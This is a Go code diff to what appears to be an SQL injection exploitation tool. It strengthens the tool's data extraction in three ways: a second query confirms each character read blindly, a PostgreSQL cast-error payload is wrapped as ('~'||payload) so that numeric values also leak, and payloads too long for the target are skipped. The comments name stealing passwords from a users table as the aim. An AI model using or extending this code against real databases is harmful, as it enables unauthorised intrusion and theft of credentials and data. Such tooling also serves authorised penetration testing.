@@ -4,6 +4,7 @@ import (
 	"context"
 	"fmt"
 	"net/http"
+	"regexp"
 	"strings"
 	"sync"
 
@@ -286,8 +287,46 @@ func usesPageRatio(cases []string) bool {
 	return len(cases) == 1 && strings.EqualFold(strings.TrimSpace(cases[0]), "Page Ratio")
 }
 
-// extractCharAt extracts one character at position pos using the given operator.
+// extractCharAt extracts one character at position pos using the given
+// operator, and on a noisy channel checks the answer before returning it.
+//
+// The search and the check ask different questions: the search compares
+// (`> mid`, `NOT BETWEEN`, `IN(...)`), the check asserts (`= ch`). A character
+// that survives both was read the same way twice by two different means.
 func extractCharAt(
+	ctx context.Context,
+	cfg *config.Config,
+	rs *config.RunState,
+	client *request.Client,
+	ectx ExtractionCtx,
+	dataPL, queryable string,
+	pos int,
+	op OperatorType,
+) (rune, error) {
+	ch, err := searchCharAt(ctx, cfg, rs, client, ectx, dataPL, queryable, pos, op)
+	if err != nil || !needsCharConfirmation(ectx) {
+		return ch, err
+	}
+	for attempt := 0; ; attempt++ {
+		ok, cerr := confirmCharAt(ctx, cfg, rs, client, ectx, dataPL, queryable, pos, ch)
+		if cerr != nil || ok {
+			// A failed confirmation request is not a failed character: the
+			// search result stands rather than being thrown away.
+			return ch, nil
+		}
+		if attempt >= charResearchAttempts {
+			warnUnverifiedChar(pos, ch)
+			return ch, nil
+		}
+		ch, err = searchCharAt(ctx, cfg, rs, client, ectx, dataPL, queryable, pos, op)
+		if err != nil {
+			return 0, err
+		}
+	}
+}
+
+// searchCharAt runs the configured search for one character.
+func searchCharAt(
 	ctx context.Context,
 	cfg *config.Config,
 	rs *config.RunState,
@@ -435,6 +474,7 @@ func (e *GhauriExtractor) fetchCharsSequential(
 		}
 		chars = append(chars, ch)
 		partial = string(chars)
+		reportProgress(cfg, ectx, dumpType, partial, length)
 		if e.sess != nil && cfg.SessionDir != "" && dumpType != "" {
 			_ = e.sess.UpsertResult(cfg.SessionDir, dumpType, partial, length)
 		}
@@ -515,6 +555,32 @@ func (e *GhauriExtractor) fetchCharsThreaded(
 	return result, nil
 }
 
+// castVector matches the compact PostgreSQL error vector, which leaks a value
+// by casting it to INT and letting the cast fail.
+var castVector = regexp.MustCompile(`(?i)\[INFERENCE\]\s*::\s*INT`)
+
+// expandTextCoercion appends a text-coerced variant of every query payload
+// when extraction runs through a bare cast vector.
+//
+// `(SELECT password FROM users LIMIT 1)::INT` fails and prints the password,
+// which is the whole point -- but `(SELECT COUNT(*) FROM users)::INT`
+// *succeeds*, because a count is already a number. No cast error, no error
+// message, nothing to read. Concatenating a character in front forces the
+// value into text so the cast fails for numeric results too; cast_error drops
+// the leading '~' back off. The plain form is kept first and tried first: it
+// is shorter, and on a target that truncates its query the shortest form is
+// often the only one that fits.
+func expandTextCoercion(queryPayloads []string, vector, backend string) []string {
+	if backend != "PostgreSQL" || !castVector.MatchString(vector) {
+		return queryPayloads
+	}
+	out := make([]string, 0, len(queryPayloads)*2)
+	for _, pl := range queryPayloads {
+		out = append(out, pl, "('~'||"+pl+")")
+	}
+	return out
+}
+
 // fetchUsingErrorVector extracts data via error-based SQLi.
 func (e *GhauriExtractor) fetchUsingErrorVector(
 	ctx context.Context,
@@ -545,11 +611,20 @@ func (e *GhauriExtractor) fetchUsingErrorVector(
 		payloads.Regex["generic"],
 		payloads.Regex["generic_errors"],
 		payloads.Regex["mssql_string"],
+		payloads.Regex["cast_error"],
 	}
 
 	vector := ectx.Vector
-	for _, pl := range queryPayloads {
+	skipped := 0
+	for _, pl := range expandTextCoercion(queryPayloads, vector, ectx.Backend) {
 		expr := strings.ReplaceAll(vector, "[INFERENCE]", pl)
+		// A target that truncates the statement it builds cuts an over-long
+		// payload mid-expression, so it answers with a parse error instead of
+		// the value. Skip it rather than read the parse error as a failure.
+		if cfg.MaxPayloadLen > 0 && len(expr) > cfg.MaxPayloadLen {
+			skipped++
+			continue
+		}
 		resp, err := inject.Expression(ctx, cfg, rs, client, injectCtx(ectx), expr, false)
 		if err != nil {
 			continue
@@ -561,6 +636,11 @@ func (e *GhauriExtractor) fetchUsingErrorVector(
 			}
 			return PayloadResponse{OK: true, Result: value, Payload: pl}, nil
 		}
+	}
+	if skipped > 0 {
+		return PayloadResponse{OK: false, Error: fmt.Sprintf(
+			"error-based extraction failed (%d payload(s) skipped: longer than --max-payload-len %d)",
+			skipped, cfg.MaxPayloadLen)}, nil
 	}
 	return PayloadResponse{OK: false, Error: "error-based extraction failed"}, nil
 }
